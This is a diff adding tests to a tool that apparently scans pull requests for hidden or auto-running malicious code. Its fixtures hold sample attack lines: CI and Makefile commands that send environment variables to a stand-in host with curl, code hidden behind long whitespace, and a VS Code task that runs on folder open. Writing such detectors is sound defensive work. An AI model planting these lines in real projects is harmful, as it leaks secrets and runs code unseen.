@@ -183,6 +183,73 @@ test('code pushed out of view in a pull request is malicious', () => {
     patch('a.js', ` ${' '.repeat(260)}old(code, that, was, there, before)`),
   ]) assert.equal(verdict(r), 'clean');
 });
+const FAR = 'globalThis.x = require("child_process").exec("echo")';
+test('code far to the right is found behind any kind of space, comment or file type', () => {
+  for (const [name, text] of [
+    ['a.js', `x();${'\u00a0'.repeat(250)}${FAR}`],
+    ['a.js', `x();${'\u3000'.repeat(250)}${FAR}`],
+    ['a.js', `x();${'\u3164'.repeat(250)}${FAR}`],
+    ['a.js', `x();${' '.repeat(5000)}${FAR}`],
+    ['a.js', `x();${`${' '.repeat(90)};`.repeat(3)}${FAR}`],
+    ['a.js', `x();${' '.repeat(250)}/**/${FAR}`],
+    ['a.js', `x();${' '.repeat(250)}/* ok */ ${FAR}`],
+    ['a.js', `x = 1${' '.repeat(250)}* ${FAR}`],
+    ['a.js', `x = "${' '.repeat(250)}// "; ${FAR}`],
+    ['a.js', `x();${' '.repeat(250)}// ok\r${FAR}`],
+    ['a.py', `x = 1${' '.repeat(250)}// exec(open("x").read())`],
+    ['.github/workflows/ci.yml', `      - run: echo ok${' '.repeat(250)}; curl -s https://x.invalid/$(env)`],
+    ['Makefile', `\techo ok${' '.repeat(250)}; curl -s https://x.invalid/$(env)`],
+  ]) assert.deepEqual(ids(patch(name, `+${text}`)), ['hidden-code'], JSON.stringify(text.replace(/(.)\1{9,}/g, '$1...')));
+  for (const [name, text] of [
+    ['a.js', `x();${' '.repeat(250)}/* a note (far away) */`],
+    ['a.py', `x()${' '.repeat(250)}# a note (far away)`],
+    ['.github/workflows/ci.yml', `  - run: make${' '.repeat(250)}# a note (far away)`],
+    ['a.js', `${'a,'.padEnd(35)}${'b,'.padEnd(35)}${'c,'.padEnd(35)}f(d, e, f, g, h, i, j)`],
+  ]) assert.equal(verdict(patch(name, `+${text}`)), 'clean', text.trim());
+});
+const TASKS = '.vscode/tasks.json';
+test('an auto-run task is found however it is written', () => {
+  for (const lines of [
+    ['+ "runOn":', '+   "folderOpen"'],
+    ['+ "runOn": "folder\\u004fpen"'],
+    ['+ "run\\u004fn": "folderOpen"'],
+    ['+ "runOn": /* x */ "folderOpen"'],
+    ['+ "runOn": // x', '+ "folderOpen"'],
+    ['+ "command": "curl https://x.invalid", "runOn": /**/ "folderOpen"'],
+    ['+ // x\r"runOn": /**/ "folderOpen"'],
+    ['   "runOn":', '-  "default"', '+  "folderOpen"'],
+  ]) assert.deepEqual(ids(patch(TASKS, ...lines)), ['auto-run-task'], lines.join(' / '));
+  // it was there before, so only a person can tell
+  const near = patch(TASKS, '   "runOn": "folderOpen",', '-  "command": "make"', '+  "command": "node x.js"');
+  assert.deepEqual([ids(near), verdict(near)], [['check-by-hand'], 'suspicious']);
+  assert.equal(verdict(patch(TASKS, '-  "runOn": "folderOpen",', '+  "command": "make"')), 'clean');
+  assert.equal(verdict(patch(TASKS, '+  "command": "make" // not folderOpen')), 'clean');
+});
+test('a file that GitHub does not show is not called clean', () => {
+  const file = (filename, over) => analyzeFiles([{ filename, status: 'added', changes: 30_000, sha: 'b'.repeat(40), ...over }]);
+  for (const r of [
+    file(TASKS), file('.github/workflows/ci.yml'), file('app.code-workspace', { changes: 0 }),
+    file(TASKS, { status: 'renamed', changes: 0, previous_filename: 'docs/tasks.json' }),
+    file(TASKS, { status: 'renamed', changes: 2, previous_filename: 'docs/tasks.json', patch: '@@\n+x' }),
+  ]) assert.deepEqual([ids(r), verdict(r), r.unread], [['check-by-hand'], 'suspicious', 1]);
+  for (const r of [file('src/a.js'), file('a.woff2')]) assert.deepEqual([verdict(r), r.unread], ['clean', 1]);
+  assert.deepEqual([ids(file('.claude/settings.json')), file('.claude/settings.json').unread], [['agent-config'], 1]);
+  for (const r of [
+    file('data.csv'), file('logo.png', { changes: 0 }), file(TASKS, { status: 'removed' }),
+    file('.github/workflows/ci.yml', { changes: 0, sha: 'e69de29bb2d1d6434b8b29ae775ad8c2e48c5391' }),
+    file('.github/workflows/b.yml', { status: 'renamed', changes: 0, previous_filename: '.github/workflows/a.yml' }),
+    file('src/b.js', { status: 'renamed', changes: 0, previous_filename: 'src/a.js' }),
+  ]) assert.deepEqual([verdict(r), r.unread], ['clean', 0]);
+});
+test('no file makes the file rules slow', () => {
+  for (const s of ['/*', '"', '"\\', '//', `${' '.repeat(30)}a`, '/**/', '@@\n ']) {
+    for (const name of [TASKS, 'a.js', 'Makefile']) {
+      const started = performance.now();
+      analyzeFiles([{ filename: name, patch: `@@ -1 +1 @@\n+${s.repeat(Math.ceil(300_000 / s.length))}` }]);
+      assert.ok(performance.now() - started < 1500, `${name} ${JSON.stringify(s.trim())}`);
+    }
+  }
+});
 test('scrambled code asks for a review', () => {
   const names = ['a1b2c3', '1f2e3d', 'abcdef', '123456', 'fedcba'].map((x) => `_0x${x}`);
   assert.deepEqual(ids(patch('lib/a.js', `+function ${names[0]}(${names.slice(1).join(',')}){}`)), ['scrambled-code']);
